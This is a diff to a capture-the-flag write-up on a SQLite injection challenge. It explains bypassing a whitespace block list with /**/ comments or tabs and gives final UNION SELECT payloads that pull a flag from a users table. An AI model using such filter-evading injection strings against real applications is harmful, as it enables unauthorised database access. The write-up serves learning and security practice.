@@ -33,7 +33,7 @@ The blocked list include space, newline, carriage return, form feed, vertical ta
 
 >BLOCKED_WS = [" ", "\n", "\r", "\f", "\v"]
 
-So I searched for `sqlite bypass whitespace` and found that SQLite treats `/**/` as ignorable whitespace. And there we have our payload:
+So I searched for `sqlite bypass whitespace` and found that SQLite treats `/**/` as ignorable whitespace. The previous `SELECT` command included four elements, but the first `id` element is an `INTEGER`, so we can put our `flag` anywhere among the other three. And there we have our payload:
 
 ![payload1](./images/14.png)
 
@@ -44,6 +44,7 @@ After the contest, I found out that there was an easier solution, the blocked li
 ### Final payloads
 
 a'/**/union/**/select/**/null,null,null,flag/**/from/**/users;--/**/-
+
 a'	union	select	null,null,null,flag	from	users;--	-
 
 ### Flag
